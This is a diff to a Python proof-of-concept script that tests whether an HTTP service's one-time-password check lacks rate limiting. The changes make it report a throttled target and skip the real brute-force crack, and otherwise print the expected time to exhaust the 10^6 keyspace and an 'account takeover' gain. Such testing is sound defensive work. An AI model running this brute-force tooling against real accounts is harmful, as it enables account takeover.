@@ -69,8 +69,13 @@ def part_a_no_lockout(conn, n=3000):
     print(f"    status codes returned: {codes_seen}")
     print(f"    HTTP 429 (rate limited)? {'YES' if 429 in codes_seen else 'NO - never throttled'}")
     print(f"    latency: avg {avg_ms:.2f} ms | first-100 {p_first:.2f} ms | last-100 {p_last:.2f} ms")
-    print(f"    -> no backoff: latency is flat from first to last attempt")
+    if 429 not in codes_seen:
+        print(f"    -> no backoff: latency is flat from first to last attempt")
     print(f"    measured throughput ~ {rps:.0f} req/s")
+    if 429 in codes_seen:
+        accepted = codes_seen.get(400, 0)
+        print(f"    => throttled after {accepted} wrong guesses; the 10^6 keyspace is out of reach.")
+        return None
     exp = 5e5 / rps
     print(f"    => full 10^6 keyspace is reachable; expected crack ~ {exp:.0f}s "
           f"({exp/60:.1f} min), worst ~ {exp*2/60:.1f} min. A lockout would cap this at N tries.")
@@ -118,16 +123,22 @@ def main():
     print("Target:", f"http://{HOST}:{PORT}")
     print("=" * 68)
     conn = http.client.HTTPConnection(HOST, PORT)
-    part_a_no_lockout(conn)
-    if os.environ.get("OTP_CRACK", "1") != "0":
+    rps = part_a_no_lockout(conn)
+    if rps is None:
+        print("\n[B] skipped - the target throttles, there is nothing to brute-force.")
+        print("    (Whether that throttle can be RESET is attack_otp_lockout_reset.py.)")
+    elif os.environ.get("OTP_CRACK", "1") != "0":
         part_b_real_crack(conn)
     else:
         print("\n[B] skipped (OTP_CRACK=0) - Part A already proves the missing control.")
     print("\n" + "-" * 68)
-    print("[+] ATTACKER GAIN - unlimited OTP attempts let brute force reach the")
-    print("    entire 10^6 space; combined with the low entropy this yields")
-    print("    account takeover. The control that was missing is a per-account/")
-    print("    per-IP attempt cap with lockout. (CWE-307)")
+    if rps is None:
+        print("[-] Brute force blocked - attempts are capped (HTTP 429).")
+    else:
+        print("[+] ATTACKER GAIN - unlimited OTP attempts let brute force reach the")
+        print("    entire 10^6 space; combined with the low entropy this yields")
+        print("    account takeover. The control that was missing is a per-account/")
+        print("    per-IP attempt cap with lockout. (CWE-307)")
     print("-" * 68)
 
 
